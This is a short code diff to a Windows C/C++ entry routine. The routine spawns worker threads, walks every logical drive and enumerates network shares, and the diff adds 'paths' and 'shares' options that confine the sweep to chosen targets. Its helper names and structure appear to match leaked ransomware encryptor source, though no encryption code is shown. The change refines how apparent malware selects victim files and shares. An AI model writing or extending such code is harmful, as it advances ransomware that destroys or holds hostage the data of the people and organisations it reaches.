@@ -294,7 +294,7 @@ void entry() {
     DWORD dwThreads = lcSysInfo.dwNumberOfProcessors * 2;
     _que_initialize(lcSysInfo.dwNumberOfProcessors * 3);
 
-    WCHAR* lanPos = argz_value(argc, argv, L"lan");
+    WCHAR* lanPos = argz_value(argc, argv, L"lan"); WCHAR* argPaths = argz_value(argc, argv, L"paths"); WCHAR* argShares = argz_value(argc, argv, L"shares"); bool confined = (argPaths != 0 || argShares != 0);
     LPNETRESOURCEW lpRes = 0;
     if (HANDLE* hThreads = (HANDLE*)_halloc(dwThreads * sizeof(HANDLE))) {
         for (int i = 0; i < dwThreads; i++) {
@@ -339,11 +339,11 @@ void entry() {
             } while (--count);
         }
 
-        if (lstrcmpW(lanPos, L"before") == 0) {
+        if (!confined && lstrcmpW(lanPos, L"before") == 0) {
             find_files_network(lpRes);
         }
 
-        if (DWORD dwDrives = GetLogicalDrives()) {
+        if (DWORD dwDrives = confined ? 0 : GetLogicalDrives()) {
             for (WCHAR disk = L'A'; disk <= L'Z'; ++disk)
             {
                 if (dwDrives & 1)
@@ -377,7 +377,7 @@ void entry() {
             }
         }
 
-        if (lstrcmpW(lanPos, L"after") == 0 || lanPos == 0) {
+        if (!confined && (lstrcmpW(lanPos, L"after") == 0 || lanPos == 0)) {
             find_files_network(lpRes);
         }
 
